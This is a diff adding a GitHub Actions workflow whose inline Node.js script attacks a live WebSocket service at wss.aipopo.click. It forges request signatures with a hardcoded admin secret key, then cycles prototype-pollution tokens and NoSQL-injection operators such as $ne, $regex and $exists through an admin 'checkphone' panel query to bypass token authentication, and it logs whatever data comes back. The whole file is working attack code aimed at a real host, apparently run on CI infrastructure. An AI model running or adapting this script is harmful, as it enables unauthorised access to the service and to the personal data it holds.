@@ -1,0 +1,17 @@
+name: wsauthlogic
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: WebSocket prototype and NoSQL token bypass checks
+        run: |
+          node - <<'JS'
+          const KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M';
+          function sig(e){const n=e+':'+KEY;let r=0,s=1;for(let o=0;o<n.length;o++){const c=n.charCodeAt(o);r=(r+c*(o+1))%999999937;s=s*(c%97+1)%999999929}const i=(r*1e6+s%1e6).toString();return btoa(e+'.'+i).replace(/=/g,'')}
+          const ts=Math.floor(Date.now()/1000),sg=sig(ts),sleep=ms=>new Promise(r=>setTimeout(r,ms));
+          const toks=['__proto__','constructor','prototype','toString','valueOf','hasOwnProperty','__defineGetter__','__lookupGetter__',{ $ne:null },{ $ne:'' },{ $gt:'' },{ $gte:'' },{ $exists:true },{ $regex:'.*' },{ $in:['admin'] },{ $eq:null }];
+          function one(token){return new Promise(resolve=>{const ws=new WebSocket('wss://wss.aipopo.click/api/ws/');let msgs=[];let done=false;const fin=()=>{if(done)return;done=true;try{ws.close()}catch{};resolve(msgs)};ws.onopen=()=>ws.send(JSON.stringify({itype:'slr_panel',subc:'checkphone',token,page:1,pageSize:10,filters:{},timestamp:ts,signature:sg}));ws.onmessage=e=>{const s=String(e.data);msgs.push(s.slice(0,10000));if(s.includes('auth_error')||s.includes('checkphone'))setTimeout(fin,300)};ws.onerror=e=>msgs.push('ERR '+String(e.message||e));setTimeout(fin,4000)})}
+          (async()=>{for(const t of toks){const m=await one(t);console.log('LOGIC',JSON.stringify(t));for(const x of m)console.log('MSG',x)}process.exit(0)})()
+          JS
